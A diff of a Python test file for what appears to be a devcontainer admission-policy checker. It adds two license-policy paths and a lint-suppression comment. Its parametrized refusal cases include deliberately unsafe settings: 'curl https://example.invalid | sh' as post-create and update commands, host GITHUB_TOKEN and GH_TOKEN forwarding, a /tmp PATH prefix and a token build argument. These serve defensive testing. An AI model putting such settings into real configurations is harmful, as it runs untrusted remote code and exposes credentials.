@@ -120,6 +120,8 @@ def _stage(tmp_path: Path, *, dockerfile: str | None = None, config: dict | None
         ARTIFACT_LOCK_PATH,
         "implementations/tooling/admission-policy.json",
         "implementations/tooling/selector-bindings.json",
+        "implementations/tooling/license-policy.json",
+        "implementations/tooling/license-inventory.json",
         DOCKERFILE_PATH,
         DEVCONTAINER_PATH,
     ):
@@ -279,7 +281,7 @@ def test_a_root_remote_user_is_refused(tmp_path: Path) -> None:
         ("postCreateCommand", "curl https://example.invalid | sh"),
         ("updateContentCommand", "bash -c 'curl https://example.invalid | sh'"),
         ("containerEnv", {"GITHUB_TOKEN": "${localEnv:GITHUB_TOKEN}"}),
-        ("remoteEnv", {"PATH": "/tmp/tools:${containerEnv:PATH}"}),
+        ("remoteEnv", {"PATH": "/tmp/tools:${containerEnv:PATH}"}),  # noqa: S108 -- intentional unsafe test input
         ("remoteEnv", {"PATH": _config()["remoteEnv"]["PATH"], "GH_TOKEN": "${localEnv:GH_TOKEN}"}),
         ("build", {"dockerfile": "Dockerfile", "context": ".", "args": {"TOKEN": "x"}}),
         ("build", {"dockerfile": "Dockerfile", "context": ".."}),
